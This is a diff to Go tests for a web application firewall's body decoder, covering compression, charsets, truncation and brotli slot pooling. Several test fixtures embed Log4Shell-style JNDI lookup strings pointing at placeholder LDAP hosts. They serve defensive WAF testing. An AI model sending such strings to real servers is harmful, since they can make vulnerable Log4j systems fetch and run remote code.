@@ -23,6 +23,12 @@ import (
 
 const wafDecodeJSON = `{"q":"${jndi:ldap://e2e.invalid/a}"}`
 
+// decodeWAFBodyParts is decodeWAFBody on the in-path slots, as values.
+func decodeWAFBodyParts(raw []byte, truncated bool, encoding, ctype string, limit int) ([]byte, bool, bool) {
+	v := decodeWAFBody(wafBrotliDecodes, raw, truncated, encoding, ctype, limit)
+	return v.Body, v.Truncated, v.Sent != nil
+}
+
 func gzipBytes(t *testing.T, s string) []byte {
 	t.Helper()
 	var b bytes.Buffer
@@ -118,7 +124,7 @@ func TestDecodeWAFBody(t *testing.T) {
 		{name: "gzip and utf-16", encoding: "gzip", ctype: "application/json; charset=utf-16", raw: gzipBytes(t, string(utf16LE)), want: wafDecodeJSON},
 	} {
 		t.Run(tc.name, func(t *testing.T) {
-			got, truncated, _ := decodeWAFBody(tc.raw, tc.rawTruncated, tc.encoding, tc.ctype, limit)
+			got, truncated, _ := decodeWAFBodyParts(tc.raw, tc.rawTruncated, tc.encoding, tc.ctype, limit)
 			if tc.name == "gzip prefix decodes what it can" {
 				if !strings.HasPrefix(wafDecodeJSON+strings.Repeat("b", 4000), string(got)) || !truncated {
 					t.Fatalf("got %q truncated=%v, want a prefix of the body, truncated", got, truncated)
@@ -201,7 +207,7 @@ func TestDecodeWAFBodyChanged(t *testing.T) {
 		{"corrupt deflate", "deflate", "application/json", []byte(wafDecodeJSON), false},
 		{"latin-1", "", "text/plain; charset=iso-8859-1", []byte("caf\xe9"), false},
 	} {
-		if _, _, got := decodeWAFBody(tc.raw, false, tc.encoding, tc.ctype, 1024); got != tc.want {
+		if _, _, got := decodeWAFBodyParts(tc.raw, false, tc.encoding, tc.ctype, 1024); got != tc.want {
 			t.Errorf("%s: changed = %v, want %v", tc.name, got, tc.want)
 		}
 	}
@@ -225,7 +231,7 @@ func TestWAFInlineBodyDecodesOnce(t *testing.T) {
 	if string(small.Body) != big[:api.EdgeWAFMaxInlineBodyBytes] || !small.Truncated || len(small.Sent) == 0 {
 		t.Fatalf("small view = %d bytes (truncated %v, sent %d)", len(small.Body), small.Truncated, len(small.Sent))
 	}
-	if &b.decoded[0] != &decoded[0] {
+	if &b.decoded.Body[0] != &decoded.Body[0] {
 		t.Error("the smaller limit decoded the body again")
 	}
 }
@@ -235,7 +241,7 @@ func TestWAFInlineBodyDecodesOnce(t *testing.T) {
 func TestDecodeWAFBrotliPooled(t *testing.T) {
 	for i := range 3 {
 		body := fmt.Sprintf(`{"n":%d,"q":"${jndi:ldap://x/a}"}`, i)
-		got, err := decodeWAFBrotli(brotliBytes(body), 1024)
+		got, err := decodeWAFBrotli(wafBrotliDecodes, brotliBytes(body), 1024)
 		if err != nil || string(got) != body {
 			t.Fatalf("decode %d = %q, %v", i, got, err)
 		}
@@ -244,17 +250,17 @@ func TestDecodeWAFBrotliPooled(t *testing.T) {
 	for range cap(wafBrotliDecodes) {
 		wafBrotliDecodes <- struct{}{}
 	}
-	_, err := decodeWAFBrotli(brotliBytes("x"), 1024)
+	_, err := decodeWAFBrotli(wafBrotliDecodes, brotliBytes("x"), 1024)
 	for range cap(wafBrotliDecodes) {
 		<-wafBrotliDecodes
 	}
 	if !errors.Is(err, errWAFDecodeBusy) {
 		t.Fatalf("decode with every slot busy = %v, want errWAFDecodeBusy", err)
 	}
-	if _, err := decodeWAFBrotli([]byte("not brotli at all"), 1024); err == nil {
+	if _, err := decodeWAFBrotli(wafBrotliDecodes, []byte("not brotli at all"), 1024); err == nil {
 		t.Error("garbage decoded as brotli")
 	}
-	if got, err := decodeWAFBrotli(brotliBytes("ok"), 1024); err != nil || string(got) != "ok" {
+	if got, err := decodeWAFBrotli(wafBrotliDecodes, brotliBytes("ok"), 1024); err != nil || string(got) != "ok" {
 		t.Fatalf("decode after an error = %q, %v", got, err)
 	}
 }
